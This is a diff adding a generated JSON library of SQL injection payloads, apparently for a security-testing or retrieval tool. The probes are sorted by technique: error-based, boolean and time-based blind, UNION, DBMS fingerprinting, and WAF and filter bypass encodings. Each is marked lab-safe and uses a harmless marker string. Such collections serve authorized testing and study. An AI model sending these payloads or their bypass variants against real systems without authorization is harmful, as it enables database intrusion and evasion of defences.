@@ -1,0 +1,239 @@
+{
+  "doc_format": 1,
+  "note": "generated - edit payloads.src.json and rerun python -m rag.gen_payloads",
+  "payloads": {
+    "sqli-01-detecting-injection-points": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "driver error string or divergence from baseline",
+        "source": "HackTricks SQLi chunk, breaker probe",
+        "value": "\"",
+        "when": "double-quoted string context or JSON body field"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "driver error string appears, or response diverges from baseline",
+        "source": "HackTricks SQLi chunk, breaker probe",
+        "value": "'",
+        "when": "string-context parameter; baseline response recorded first"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "driver error string or divergence from baseline",
+        "source": "PayloadsAllTheThings SQLi (MIT), context breaker",
+        "value": "')",
+        "when": "value is wrapped in parentheses by the query (IN clauses, subqueries)"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "error or divergence distinguishes quoted from numeric context",
+        "source": "PayloadsAllTheThings SQLi (MIT), context probe",
+        "value": "1'",
+        "when": "numeric-looking parameter that may be quoted in SQL"
+      }
+    ],
+    "sqli-02-error-based": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker inside the cast error message",
+        "source": "PayloadsAllTheThings SQLi Postgres (MIT), marker-constant form",
+        "value": "' AND 1=(SELECT CAST('hbx-marker' AS int))-- -",
+        "when": "PostgreSQL fingerprint; casting failures echo their argument"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker inside the conversion error message",
+        "source": "PayloadsAllTheThings SQLi MSSQL (MIT), marker-constant form",
+        "value": "' AND 1=CONVERT(int, 'hbx-marker')-- -",
+        "when": "MSSQL fingerprint; conversion failures echo their argument"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker inside the Oracle error message",
+        "source": "PayloadsAllTheThings SQLi Oracle (MIT), marker-constant form",
+        "value": "' AND XMLType('<x>hbx-marker</x>')='1'-- -",
+        "when": "Oracle fingerprint; XML constructor failures echo their content"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "response contains 'hbx-marker' inside a MySQL XPATH error",
+        "source": "PayloadsAllTheThings SQLi MySQL (MIT), marker-constant form",
+        "value": "' AND extractvalue(1, concat(0x7e, 'hbx-marker'))-- -",
+        "when": "MySQL fingerprint (error wording or banner) and errors surface in responses"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker inside the XPATH error",
+        "source": "PayloadsAllTheThings SQLi MySQL (MIT), marker-constant form",
+        "value": "' AND updatexml(1, concat(0x7e, 'hbx-marker'), 0)-- -",
+        "when": "MySQL where extractvalue is filtered but updatexml is not"
+      }
+    ],
+    "sqli-03-boolean-based-blind": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "identical to baseline",
+        "source": "PayloadsAllTheThings SQLi (MIT), numeric pair",
+        "value": "1042 AND 1=1",
+        "when": "numeric context (no quotes needed); true half"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "seeded record hidden or state flips",
+        "source": "PayloadsAllTheThings SQLi (MIT), numeric pair",
+        "value": "1042 AND 1=2",
+        "when": "numeric context; false half"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "response identical to baseline (seeded record still shown)",
+        "source": "HackTricks SQLi chunk, seeded boolean pair",
+        "value": "1042' AND 1=1-- -",
+        "when": "seeded record 1042 renders at baseline; true-condition half of the pair"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "seeded record disappears or the page state flips",
+        "source": "HackTricks SQLi chunk, seeded boolean pair",
+        "value": "1042' AND 1=2-- -",
+        "when": "false-condition half of the pair, sent right after the true condition"
+      }
+    ],
+    "sqli-04-time-based-blind": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "bounded delay over baseline with identical body",
+        "source": "PayloadsAllTheThings SQLi Postgres (MIT), bounded delay",
+        "value": "' AND (SELECT pg_sleep(3))-- -",
+        "when": "PostgreSQL; blind with no observable content difference"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "response time exceeds baseline by at least 3s with identical body",
+        "source": "PayloadsAllTheThings SQLi MySQL (MIT), bounded delay",
+        "value": "' AND SLEEP(3)-- -",
+        "when": "MySQL; no error output and no boolean differential; baseline latency measured first"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "bounded delay over baseline with identical body",
+        "source": "PayloadsAllTheThings SQLi MSSQL (MIT), bounded delay",
+        "value": "'; WAITFOR DELAY '0:0:3'-- -",
+        "when": "MSSQL; blind with no observable content difference"
+      }
+    ],
+    "sqli-05-union-based": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker row renders alone",
+        "source": "PayloadsAllTheThings SQLi (MIT), numeric-union form",
+        "value": "0 UNION SELECT 'hbx-marker', NULL",
+        "when": "numeric id in a 2-column query; zero id yields no original rows"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "incrementing ORDER BY until the response errors reveals the column count",
+        "source": "PayloadsAllTheThings SQLi (MIT), column enumeration",
+        "value": "1042' ORDER BY 2-- -",
+        "when": "page renders query rows and a column-count probe is needed before UNION"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker string renders as an appended result row",
+        "source": "PayloadsAllTheThings SQLi (MIT), constant marker row",
+        "value": "1042' UNION SELECT NULL,'hbx-marker',NULL-- -",
+        "when": "3-column query with a string-rendered column (position found by shifting)"
+      }
+    ],
+    "sqli-06-dbms-fingerprint-quirks": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "true-state response confirms query control on any vendor",
+        "source": "PayloadsAllTheThings SQLi (MIT), portable baseline",
+        "value": "' AND 1=1-- -",
+        "when": "portable ANSI comment probe usable across vendors"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "true-state response identifies the CONCAT family",
+        "source": "PayloadsAllTheThings SQLi MySQL (MIT), concat differential",
+        "value": "' AND CONCAT('hbx','a','b')='hbxab'-- -",
+        "when": "CONCAT() probe; MySQL/MSSQL family"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "concatenated output or no error distinguishes ANSI-concat databases",
+        "source": "PayloadsAllTheThings SQLi (MIT), concat differential",
+        "value": "' || 'hbx",
+        "when": "string concatenation probe; ANSI || works on PostgreSQL/Oracle/SQLite"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "accepted '#' comment identifies MySQL where '--' also worked",
+        "source": "PayloadsAllTheThings SQLi (MIT), comment differential",
+        "value": "1042 AND 1=1#",
+        "when": "comment-syntax probe; '#' comments are MySQL-only"
+      }
+    ],
+    "sqli-07-filter-and-waf-bypass-encodings": [
+      {
+        "encoding": "url",
+        "lab_safe": true,
+        "signal": "decoded breaker produces the boolean differential",
+        "source": "PayloadsAllTheThings SQLi (MIT), URL-encoding family",
+        "value": "%27%20AND%201%3D1--%20-",
+        "when": "the value is URL-decoded before reaching the query"
+      },
+      {
+        "encoding": "partial hex literal",
+        "lab_safe": true,
+        "signal": "hex-decoded literal produces the expected boolean state",
+        "source": "PayloadsAllTheThings SQLi (MIT), hex-literal family",
+        "value": "1042' AND 1=0x31-- -",
+        "when": "digits or literals are filtered; MySQL accepts hex literals"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "mixed-case keyword bypasses the blacklist; boolean differential appears",
+        "source": "PayloadsAllTheThings SQLi (MIT), case-variant family",
+        "value": "1042' AnD 1=1-- -",
+        "when": "keyword blacklist is case-sensitive"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "true-state response returns despite the space filter",
+        "source": "PayloadsAllTheThings SQLi (MIT), comment-separator family",
+        "value": "1042'/**/AND/**/1=1-- -",
+        "when": "spaces are filtered but comments pass"
+      }
+    ]
+  },
+  "source_hash": "672c04acea17c79ae47a855fa905a9675c0c2306208ced11a95df55c1a50e70f",
+  "version": "08351fdc922e",
+  "vuln_class": "sqli"
+}
